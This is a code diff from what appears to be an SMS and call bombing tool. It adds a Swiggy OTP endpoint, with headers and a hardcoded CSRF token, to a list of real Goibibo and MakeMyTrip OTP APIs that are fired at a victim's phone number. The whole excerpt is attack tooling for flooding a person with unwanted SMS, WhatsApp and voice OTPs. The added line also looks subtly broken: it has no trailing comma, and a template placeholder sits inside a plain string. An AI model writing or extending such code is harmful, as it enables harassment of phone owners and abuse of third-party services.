@@ -47,6 +47,7 @@ function targets(num) {
     a("Goibibo SMS 7","SMS","https://goibibo.com/api/v2/auth/send-otp","POST",F,J({phoneNumber:n,otpType:"voice"})),
     a("Goibibo WA 2","WhatsApp","https://goibibo.com/v1/user/otplogin","POST",F,J({phoneNumber:n,otpType:"voice"})),
     a("Goibibo Call 4","Call","https://goibibo.com/api/v1/customers/sendOtp","POST",F,J({phoneNumber:n,otpType:"voice"})),
+    a("Swiggy 2 SMS","SMS","https://www.swiggy.com/mapi/auth/sms-otp","POST",{"__fetch_req__":"true","content-type":"application/json","platform":"mweb","user-id":"0"},J({"mobile":"${n}","_csrf":"notKojvwkyrA-uduqKILad_94LiPqLg9mPIckXUU"}))
     a("Goibibo Call 5","Call","https://goibibo.com/api/v2/login/sendotp","POST",F,J({number:n,otpOnCall:true})),
     a("Makemytrip Call 5","Call","https://makemytrip.com/gw/login-register/v1/sendOTP","POST",F,J({mobile:n})),
     a("Goibibo SMS 8","SMS","https://goibibo.com/gw/login-register/v1/sendOTP","POST",F,J({phoneNumber:n,otpType:"voice"})),
